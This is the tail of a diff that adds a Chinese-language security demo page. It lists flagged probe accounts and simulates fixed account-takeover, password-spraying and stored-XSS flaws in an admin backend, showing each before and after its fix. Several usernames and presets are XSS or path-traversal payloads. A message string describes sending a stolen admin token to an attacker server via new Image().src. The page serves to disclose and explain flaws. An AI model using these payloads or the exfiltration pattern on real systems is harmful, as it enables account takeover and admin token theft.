23:50","batch":"155"},{"id":"8418","username":"ctl396577cae05","type":"VIP_CONTROL","created":"11-03 23:52","batch":"155"},{"id":"8419","username":"pq1793721133","type":"VIP_CONTROL","created":"11-03 23:52","batch":"69"},{"id":"8420","username":"probe411a3564e","type":"VIP_VIEW","created":"11-03 23:57","batch":"155"},{"id":"8421","username":"pr411A3c24a","type":"VIP_VIEW","created":"11-03 23:59","batch":"155"},{"id":"8422","username":"pr411Beb2d9","type":"VIP_VIEW","created":"11-03 23:59","batch":"155"},{"id":"8424","username":"pc411ee68133","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8425","username":"pm0_1793721637","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8426","username":"pm1_1793721637","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8427","username":"pm2_1793721637","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8428","username":"pm3_1793721637","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8429","username":"pm4_1793721637","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8430","username":"pm5_1793721637","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8431","username":"pm6_1793721637","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8432","username":"pm7_1793721637","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8433","username":"pm8_1793721637","type":"VIP_CONTROL","created":"11-04 00:00","batch":"155"},{"id":"8434","username":"pm9_1793721637","type":"VIP_CONTROL","created":"11-04 00:01","batch":"155"},{"id":"8435","username":"pm10_1793721637","type":"VIP_CONTROL","created":"11-04 00:01","batch":"155"},{"id":"8436","username":"pm11_1793721637","type":"VIP_CONTROL","created":"11-04 00:01","batch":"155"},{"id":"8437","username":"pm12_1793721637","type":"VIP_CONTROL","created":"11-04 00:01","batch":"155"},{"id":"8438","username":"pm13_1793721637","type":"VIP_CONTROL","created":"11-04 00:01","batch":"155"},{"id":"8439","username":"pm14_1793721637","type":"VIP_CONTROL","created":"11-04 00:01","batch":"155"},{"id":"8440","username":"PC_0000000000000000","type":"VIP_CONTROL","created":"11-04 00:02","batch":"155"},{"id":"8441","username":"PC_3973973973973973","type":"VIP_CONTROL","created":"11-04 00:02","batch":"155"},{"id":"8443","username":"m38637218330x","type":"VIP_CONTROL","created":"11-04 00:03","batch":"155"},{"id":"8444","username":"z000tkgcuwe4","type":"VIP_CONTROL","created":"11-04 00:04","batch":"155"},{"id":"8445","username":"z0005v3oq5iv","type":"VIP_CONTROL","created":"11-04 00:04","batch":"155"},{"id":"8446","username":"z001xmj3y8gs","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8447","username":"z002vbz6frac","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8448","username":"z00328wnchkj","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8449","username":"z0043ln3w507","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8450","username":"z005ny4rdkck","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8451","username":"z006640ktlki","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8452","username":"z007zqwpklgg","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8453","username":"z008bz4d79zp","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8454","username":"z0090ydi0ujg","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8455","username":"z010kmzesy60","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8456","username":"z011a77ykso4","type":"VIP_CONTROL","created":"11-04 00:05","batch":"155"},{"id":"8458","username":"dmlu9l0dof","type":"VIP_VIEW","created":"11-04 00:05","batch":"155"},{"id":"8459","username":"c158sqvso5v7","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8460","username":"c85947deqb6f","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8461","username":"c534evzbv232","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8462","username":"c284yr0lf7gq","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8463","username":"c607cpvkkzgo","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8464","username":"c042xbxq4076","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8465","username":"c760ziv1v7cf","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8466","username":"c664ry3k6cxv","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8467","username":"PC_465AA00BB11CC22D","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8468","username":"pc411z182c46","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8469","username":"pc411z20a4bb","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8470","username":"PC_465T000000000001","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8471","username":"PC_465T000000000002","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8472","username":"PC_465T000000000003","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8473","username":"PC_465T000000000004","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8474","username":"PC_465T000000000005","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8475","username":"PC_465T000000000007","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8476","username":"PC_465T000000000008","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8477","username":"PC_465T000000000009","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8478","username":"PC_465T000000000010","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8479","username":"PC_465T000000000011","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8480","username":"PC_465T000000000012","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8481","username":"PC_465T000000000013","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8482","username":"PC_465T000000000014","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8483","username":"PC_465T000000000015","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8484","username":"PC_465T000000000016","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8485","username":"PC_465T000000000017","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8486","username":"PC_465T000000000018","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8487","username":"PC_465T000000000019","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8488","username":"PC_465T000000000020","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8489","username":"PC_465T000000000021","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8490","username":"PC_465T000000000022","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8491","username":"PC_465T000000000023","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8492","username":"PC_465T000000000024","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8493","username":"PC_465T000000000025","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8494","username":"PC_465T000000000026","type":"VIP_CONTROL","created":"11-04 00:06","batch":"155"},{"id":"8495","username":"PC_465T000000000027","type":"VIP_CONTROL","created":"11-04 00:07","batch":"155"},{"id":"8496","username":"PC_465BB00CC22DD33E","type":"VIP_CONTROL","created":"11-04 00:08","batch":"155"},{"id":"8497","username":"PC_4764764764764764","type":"VIP_CONTROL","created":"11-04 00:08","batch":"155"},{"id":"8498","username":"PC_14021990","type":"VIP_CONTROL","created":"11-04 00:09","batch":"155"},{"id":"8499","username":"PC_75D3F999E3EC4E06","type":"VIP_CONTROL","created":"11-04 00:09","batch":"155"},{"id":"8500","username":"PC_87CFD47E1489134C","type":"VIP_CONTROL","created":"11-04 00:09","batch":"155"},{"id":"8501","username":"PC_","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8502","username":"PC_../../etc","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8503","username":"PC_\u003cimg src=x onerror=alert(1)\u003e","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8504","username":"PC_\u003csvg/onload=alert(1)\u003e","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8505","username":"PC_\"\u003e\u003cimg src=x\u003e","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8506","username":"PC_\u0027;alert(1);//","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8507","username":"PC_\u003cb\u003ex\u003c/b\u003e","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8508","username":"PC_test465xss","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8509","username":"PC_test465xss2","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8510","username":"PC_AAAAAAAAAAAA","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8511","username":"PC_476NEWNEWNEWNEW","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8512","username":"PC_yyds11223344","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8513","username":"PC_L6666666666","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8514","username":"PC_facai001","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8515","username":"PC_admin","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8516","username":"PC_\u003cscript\u003ealert(1)\u003c/script\u003e","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8517","username":"PC_465AA00BB11CC22D\u0000zzz","type":"VIP_CONTROL","created":"11-04 00:10","batch":"155"},{"id":"8518","username":"PC_476CREATED1","type":"VIP_CONTROL","created":"11-04 00:11","batch":"155"},{"id":"8519","username":"PC_476CREATED2","type":"VIP_CONTROL","created":"11-04 00:11","batch":"155"},{"id":"8520","username":"PC_othername476","type":"VIP_CONTROL","created":"11-04 00:11","batch":"155"},{"id":"8521","username":"pc_476CREATED4","type":"VIP_CONTROL","created":"11-04 00:11","batch":"155"},{"id":"8522","username":"PC_465CC00DD33EE44F","type":"VIP_CONTROL","created":"11-04 00:11","batch":"155"},{"id":"8523","username":"PC_CJH888888","type":"VIP_CONTROL","created":"11-04 00:12","batch":"155"},{"id":"8524","username":"PC_D16378B2","type":"VIP_CONTROL","created":"11-04 00:12","batch":"155"},{"id":"8525","username":"PC_465NICK000","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8526","username":"PC_465NICK001","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8527","username":"PC_465NICK002","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8528","username":"PC_465NICK003","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8529","username":"PC_465NICK004","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8530","username":"PC_465NICK005","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8531","username":"PC_465NICK006","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8532","username":"PC_465NICK007","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8533","username":"PC_465NICK008","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8534","username":"PC_465NICK009","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8535","username":"PC_465NICK010","type":"VIP_CONTROL","created":"11-04 00:13","batch":"155"},{"id":"8536","username":"PC_i529img\u003csvg/onload=alert(1)\u003eAA","type":"VIP_CONTROL","created":"11-04 00:19","batch":"155"},{"id":"8537","username":"k9probe529a","type":"VIP_VIEW","created":"11-04 00:21","batch":"155"},{"id":"8538","username":"abtzjchq","type":"VIP_VIEW","created":"11-04 00:22","batch":"69"},{"id":"8539","username":"PC_dev529ab","type":"VIP_CONTROL","created":"11-04 00:24","batch":"155"},{"id":"8540","username":"PC_i529V\u003cimg src=x onerror=alert(document.domain)\u003e","type":"VIP_CONTROL","created":"11-04 00:25","batch":"155"},{"id":"8554","username":"i818dh3m84yuy","type":"VIP_VIEW","created":"11-04 09:41","batch":"today"}];
+
+/* ---------- 漏洞① ---------- */
+let v1db;
+function v1reset() {
+  v1db = { 'PC_167E9D5E8A6CA278': { pwd: '123456', note: '真实电脑的子进程号' }, 'yyds11223344': { pwd: '(用户自己的密码)', note: '真人 PC 号' } };
+  v1show(); document.getElementById('v1out').textContent = '';
+}
+function v1show() { document.getElementById('v1db').textContent = JSON.stringify(v1db, null, 2); }
+function v1(mode) {
+  const u = document.getElementById('v1u').value.trim(), p = document.getElementById('v1p').value, d = document.getElementById('v1d').value.trim();
+  const out = document.getElementById('v1out'); out.className = 'out';
+  const isPc = /^(pc_|zjc_)/i.test(u);
+  let msg;
+  if (mode === 'old') {
+    if (!isPc) { msg = '不是 PC_/zjc_ 开头：走普通登录，校验密码'; }
+    else if (!v1db[u]) { v1db[u] = { pwd: p, note: '攻击者建的号' }; msg = '账号不存在 → 直接新建，密码 = 请求里的（' + p + '）→ 登录成功'; out.className = 'alarm'; }
+    else if (v1db[u].pwd !== p) { v1db[u].pwd = p; v1db[u].note += '（密码已被改）'; msg = '密码对不上 → 把服务器密码改成请求里的 → 登录成功。原主人从此登不上，账号归攻击者'; out.className = 'alarm'; }
+    else msg = '密码正确 → 登录成功';
+  } else {
+    const fmt = /^PC_[0-9A-F]{16}(_OTG)?$/;
+    if (!isPc) msg = '不是 PC_/zjc_ 开头：走普通登录，校验密码';
+    else if (u.toUpperCase() !== d.toUpperCase()) msg = '用户名不是本机设备号（pcDeviceId）→ 这个账号一律不动；只会改用 pcDeviceId 那台电脑自己的 PC_ 号、固定密码 123456 登录';
+    else if (!v1db[u]) { if (!fmt.test(u)) msg = '名字不是 PC_ + 16 位设备号格式 → 不建号 → 账户不存在'; else { v1db[u] = { pwd: '123456', note: '新电脑自动建号（固定密码）' }; msg = '本机新设备号 → 建号，密码固定 123456'; } }
+    else if (v1db[u].pwd !== p) { v1db[u].pwd = '123456'; msg = '请求里的密码（' + p + '）不会写进服务器，只会校准回 zjc_worker 的固定密码 123456 再登录——攻击者设不了自己的密码，抢不走（PC_ 号本来就是固定 123456 的设计）'; }
+    else msg = '密码正确 → 登录成功';
+    out.className = 'ok';
+  }
+  out.textContent = (mode === 'old' ? '【修复前】' : '【修复后】') + msg;
+  v1show();
+}
+
+/* ---------- 漏洞③ ---------- */
+function v3(mode) {
+  const pw = ['888888', '123456', 'a8k2mz', '888888', 'qwe2580', '123456', '888888', 'x7n4pa'];
+  const users = Array.from({ length: 40 }, (_, i) => ({ u: 'user' + String(i + 1).padStart(2, '0'), p: pw[i % pw.length] }));
+  const lines = []; let ok = 0, failedUsers = new Set(), blocked = false;
+  for (const x of users) {
+    for (const guess of ['888888', '123456']) {
+      if (mode === 'new' && blocked) { lines.push(`${x.u}  ← 429 登录失败次数过多，请 30 分钟后再试`); break; }
+      if (x.p === guess) { ok++; lines.push(`${x.u}  试 ${guess}  ✔ 登进去了`); break; }
+      failedUsers.add(x.u);
+      if (mode === 'new' && failedUsers.size >= 8) { blocked = true; lines.push(`${x.u}  试 ${guess}  ✘   → 同一 IP 已在 8 个账号上失败，封 IP 30 分钟`); break; }
+    }
+    if (mode === 'new' && blocked && lines.length > 14) { lines.push('…后面全部 429'); break; }
+  }
+  document.getElementById('v3out').textContent = `${mode === 'old' ? '【修复前】不限次数' : '【修复后】登录限制'}：登进 ${ok} 个\n` + lines.slice(0, 22).join('\n') + (lines.length > 22 ? '\n…' : '');
+}
+
+/* ---------- 漏洞④ ---------- */
+const V4_PRESETS = ['PC_<script>stealDemo()<\/script>', 'PC_<img src=x onerror="stealDemo()">'];
+localStorage.setItem('demo_admin_token', 'eyJhbGciOiJIUzUxMiJ9.DEMO-ADMIN-TOKEN-假的.仅本页演示');
+function v4preset(i) { document.getElementById('v4u').value = V4_PRESETS[i]; }
+function escapeHtml(s) { return String(s ?? '').replace(/[&<>"']/g, c => ({ '&': '&amp;', '<': '&lt;', '>': '&gt;', '"': '&quot;', "'": '&#39;' }[c])); }
+function stealDemo() {
+  const t = localStorage.getItem('demo_admin_token');
+  const out = document.getElementById('v4out'); out.className = 'alarm';
+  out.textContent = '脚本在「管理员浏览器」里执行了！读到 localStorage.token = ' + t +
+    '\n真实攻击会用 new Image().src = "https://攻击者服务器/?t=" + token 发出去，拿这个令牌就能以总后台管理员身份调用 /api/admin/** 24 小时。（本页不发任何请求）';
+}
+function v4(mode) {
+  const u = document.getElementById('v4u').value;
+  const name = mode === 'old' ? u : escapeHtml(u);
+  const dlg = document.getElementById('v4dlg');
+  document.getElementById('v4out').className = 'out dim small';
+  document.getElementById('v4out').textContent = mode === 'old' ? '（看弹框里是否执行了脚本）' : '已转义：用户名只当文字显示，脚本不会执行';
+  dlg.innerHTML = '<div class="fake-dialog"><div class="t">下发推流方式</div>下发后「' + name +
+    '」的手机会退回登录页，按所选方式自动重新登录（一次性；手机要在线、新版 App）。<br>SRT：画质好，要求网络好；省流模式(SRS)：画质稳定，网络要求极低。</div>';
+}
+v4preset(1);
+
+/* ---------- 名单 ---------- */
+function renderAcc() {
+  const f = document.getElementById('accf').value, q = document.getElementById('accq').value.trim().toLowerCase();
+  const tb = document.getElementById('acctb'); tb.replaceChildren();
+  const rows = ACCOUNTS.filter(a => (f === 'all' || a.batch === f) && (!q || a.username.toLowerCase().includes(q)));
+  const label = { '155': '昨晚封', '69': '今早封', 'today': '今早新发现（未封）' };
+  rows.forEach((a, i) => {
+    const tr = document.createElement('tr');
+    [i + 1, a.username, a.type === 'VIP_CONTROL' ? 'PC' : '手机', a.created, label[a.batch] || a.batch].forEach(v => {
+      const td = document.createElement('td'); td.textContent = String(v); tr.appendChild(td);
+    });
+    tb.appendChild(tr);
+  });
+  document.getElementById('acccnt').textContent = `共 ${rows.length} 个`;
+}
+v1reset(); renderAcc();
+</script>
+</body>
+</html>
